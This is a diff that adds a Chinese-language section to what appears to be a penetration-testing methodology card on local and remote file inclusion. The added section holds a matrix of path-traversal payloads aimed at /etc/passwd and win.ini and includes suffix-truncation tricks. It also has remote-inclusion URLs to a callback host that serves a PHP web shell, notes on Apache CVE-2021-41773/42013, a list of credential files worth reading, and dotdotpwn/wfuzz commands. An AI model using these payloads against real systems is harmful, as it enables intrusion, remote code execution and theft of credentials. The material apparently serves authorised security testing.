@@ -140,6 +140,46 @@ curl -sk --path-as-is "<TARGET>/img/..%2f..%2f..%2fetc%2fpasswd"
 ```
 成立条件：`location /static { alias /home/www/static/; }`，location 与 alias 结尾斜线不匹配，`/static../` → `/home/www/static/../`。
 
+### 补充：hunt-lfi 的可执行细节
+
+**盲 LFI 的判据纪律（本卡 §2 的补充，专治「误判成读到了」）**
+
+- **报错回显路径 ≠ 读到文件**：`failed to open '/var/www/../../etc/passwd'` 只是路径格式化器的输出，说明输入进了 include 参数，不说明文件被读。
+- 真读取必须看到**文件内容**（`/etc/passwd` 里出现字面 `root:x:0:0:root:/root:`），且与已知不存在的路径（`/etc/passwd_<rand>`）有稳定差异；再补第三个已知存在的路径排除巧合。
+- 源码读取必须 `base64` 解出来是合法 PHP（乱码/空 = 没读到）；`php://filter/read=string.rot13/resource=config.php` 是另一种可读形态。
+
+**遍历编码矩阵（一条条试，别只试 `../../../`）**
+
+```text
+?file=....//....//....//etc/passwd          # 服务端剥一次 ../ → 还原成 ../
+?file=..%2f..%2f..%2fetc%2fpasswd           # 单次 URL 编码
+?file=..%252f..%252f..%252fetc%252fpasswd   # 双编码（服务端解两次）
+?file=%2e%2e%2f%2e%2e%2fetc%2fpasswd        # 点也编码
+?file=....\/....\/etc\/passwd               # 混斜杠
+?file=/etc/passwd%00.png                    # 空字节，仅 PHP < 5.3.4
+?file=%c0%ae%c0%ae%2fetc%2fpasswd           # UTF-8 overlong（老服务器）
+?file=..\..\..\windows\win.ini              # Windows
+?file=..%5c..%5c..%5cwindows%5cwin.ini
+```
+
+**追加后缀的截断绕法**：应用把 `?file=$x.".php"` 拼上去时，用 `?` 或 `#` 截断——`?file=http://<COLLAB>/shell.txt?`、`?file=../../etc/passwd%00`（老 PHP）。
+
+**RFI 不需要 RCE 也能确认**：把 `?file=` 指向 Collaborator 的 HTTP URL，**收到回调（源 IP 是目标）= 服务端真的远程取文件 → RFI 成立**，即使 `allow_url_include` 让执行失败；没有回调就不要写 RFI。
+
+```bash
+?file=http://<COLLAB>/shell.txt      # 内含 <?php system($_GET['c']); ?>
+?file=https://<COLLAB>/shell.txt?
+?file=ftp://<COLLAB>/shell.txt
+```
+
+**Apache 版本面（一行版本号就能定级）**：CVE-2021-41773（2.4.49，归一化路径里的 `%2e` → 读文件，开 `mod_cgi` 则 RCE）、CVE-2021-42013（2.4.50，双编码 `%%32%65` 绕过不完整修复）。
+
+**高价值读取清单（本卡 §3.2 之外）**：`/run/secrets/*`（容器/K8s 挂载的凭据）、`~/.docker/config.json`（registry 认证）、`~/.aws/credentials`、`app/config/parameters.yml`（Symfony，常含 DB 口令）、`.git/config`、`composer.json`；Windows：`C:\Windows\System32\inetsrv\config\applicationHost.config`（IIS 全站配置与物理路径）、`C:\inetpub\wwwroot\web.config`。
+
+**工具**：`gf lfi` 从 URL 清单筛候选参数、`wfuzz --hh <baseline-len>` 隐去基线长度、`dotdotpwn -m http -h <TARGET> -o unix` 跑遍历矩阵；Burp Intruder 跑上面的 bypass 表，Collaborator 判盲读与 RFI。
+
+**与「路径穿越」的分界**：`/download?path=../../../etc/passwd` 返回 200 但没有文件内容 = **穿越（读盘路径）**，不是包含；包含的判据是「内容被**解析/执行**」（PHP 源码被吞、或我方 `echo` 出常量）。两类结论不要混写。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
